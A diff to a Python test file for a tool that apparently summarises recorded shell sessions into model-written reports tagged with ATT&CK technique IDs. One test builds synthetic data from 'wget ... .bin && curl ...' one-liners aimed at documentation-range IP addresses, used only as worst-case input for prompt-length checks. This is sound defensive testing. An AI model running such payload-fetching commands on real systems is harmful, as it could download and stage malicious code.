@@ -141,9 +141,44 @@ class Client(unittest.TestCase):
 
     def test_brief_of_long_session_fits(self):
         cmds = [("A" * 16384 + f" {n}", "x" * 1000) for n in range(500)]
-        b = report_brief.build(make_session(cmds))
-        self.assertLess(len(report_model.build_prompt(b["text"])), report_model.MAX_PROMPT_CHARS)
+        b = report_model.fit_brief(make_session(cmds))
+        self.assertLessEqual(len(report_model.build_prompt(b["text"])), report_model.MAX_PROMPT_CHARS)
+        self.assertEqual(len(b["seqs"]), 500)            # citations still checked against every command
+
+    def test_worst_case_brief_shrinks_until_it_fits(self):
+        # Long one-liners, each with two URLs: many IOCs and long lines.
+        cmds = [(f"wget http://198.51.100.{n % 250}/p/{n}/{'x' * 90}.bin && curl http://203.0.113.{n % 250}/{n}/"
+                 + "y" * 150, "z" * 200) for n in range(500)]
+        b = report_model.fit_brief(make_session(cmds))
+        self.assertLessEqual(len(report_model.build_prompt(b["text"])), report_model.MAX_PROMPT_CHARS)
+        self.assertLess(len(b["shown"]), report_brief.MAX_BRIEF_COMMANDS)
+
+    def test_normal_session_keeps_the_full_brief(self):
+        b = report_model.fit_brief(make_session([(f"ls /tmp/{n}", "List files.") for n in range(30)]))
+        self.assertEqual(len(b["shown"]), 30)
+
+    def test_answer_budget_fits_the_context(self):
+        # The measured lowest characters-per-token ratio was 2.84 (step 6); -c 8192.
+        self.assertLessEqual(report_model.MAX_PROMPT_CHARS / 2.8 + report_model.N_PREDICT, 8192)
 
 
 if __name__ == "__main__":
     unittest.main()
+
+
+class TechniqueMenu(unittest.TestCase):
+    """The prompt's technique list must use current ATT&CK v20.1 IDs with their exact
+    official names under the right tactic, or the model copies a wrong pair."""
+
+    def test_menu_matches_attack(self):
+        techniques = report_schema.load_techniques()
+        if not techniques:
+            self.skipTest("backend/attack_techniques.json missing")
+        for tactic, items in report_model.TECHNIQUE_MENU:
+            for item, hint in items:
+                tid, name = item.split(" ", 1)
+                with self.subTest(tid=tid):
+                    self.assertEqual(report_schema.technique_name(tid, techniques), name)
+                    self.assertIn(tactic, techniques[tid]["tactics"])
+                    self.assertTrue(report_schema.name_matches(tid, name, techniques))
+                    self.assertIn(f"{item} ({hint})", report_model.REPORT_PROMPT)
